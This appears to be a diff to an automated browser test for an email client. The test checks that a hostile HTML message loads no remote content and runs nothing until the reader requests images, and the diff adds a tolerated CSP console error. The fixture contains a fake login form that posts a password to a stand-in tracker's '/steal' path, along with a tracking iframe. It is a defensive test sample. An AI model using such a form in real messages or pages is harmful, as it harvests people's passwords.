@@ -12,7 +12,8 @@ const HOSTILE = `<!doctype html><html><head>
 <form action="${TRACKER}/steal"><input name="password"><button>Send</button></form>
 <iframe src="${TRACKER}/frame"></iframe></body></html>`;
 
-test('a hostile message runs nothing and loads nothing until the person asks for its images', async ({ page, texts, office, mailbox, mail }) => {
+test('a hostile message runs nothing and loads nothing until the person asks for its images', async ({ page, texts, office, mailbox, mail, allowProblems }) => {
+  allowProblems.push(/^console\.error: Setting the document's base URI to '[^']*' violates .*"base-uri 'none'"\. The action has been blocked\.$/);
   const asked = [];
   await page.route(`${TRACKER}/**`, (route) => {
     asked.push(new URL(route.request().url()).pathname);
